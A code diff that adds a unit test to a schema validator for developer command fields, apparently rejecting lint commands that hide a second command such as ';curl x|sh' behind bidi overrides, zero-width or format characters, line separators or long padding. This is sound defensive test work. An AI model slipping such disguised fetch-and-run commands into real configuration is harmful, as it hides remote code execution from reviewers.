@@ -30,4 +30,25 @@ describe('evidence url', () => {
     expect(DevProfile.safeParse({ test: 'a\nb' }).success).toBe(false)
     expect(DevProfile.safeParse({ test: 'x\u009b2K' }).success).toBe(false)
   })
+
+  it('R1, R2: only printable ASCII, no bidi or format characters, no long padding', () => {
+    const refused = [
+      'npm run lint\u202e;curl x|sh #\u202c', // RLO ... PDF: shown reversed by a bidi terminal
+      'npm run lint\u202a\u202b\u202c\u202d x',
+      'npm run lint\u2066;curl x|sh\u2069 x', // LRI ... PDI
+      'npm run lint\u2067\u2068 x',
+      'npm\u200erun\u200f lint\u061c x',
+      'npm\u200b run lint', // ZWSP
+      'npm\u200c\u200d\u2060\ufeff\u00ad run lint',
+      'npm run lint\u{e0041} x',
+      'npm\u3164run lint',
+      'npm run lint\u2028curl x|sh',
+      'npm\u2029run lint', // (at the ends, trim() removes it)
+      'npm\u00a0run lint',
+      `npm run lint${' '.repeat(470)};curl x|sh`,
+      'npm run lint     ;curl x|sh',
+    ]
+    for (const lint of refused) expect(DevProfile.safeParse({ lint }).success, JSON.stringify(lint)).toBe(false)
+    expect(DevProfile.safeParse({ lint: 'npm run lint -- --max-warnings 0 && echo "ok    done"' }).success).toBe(true)
+  })
 })
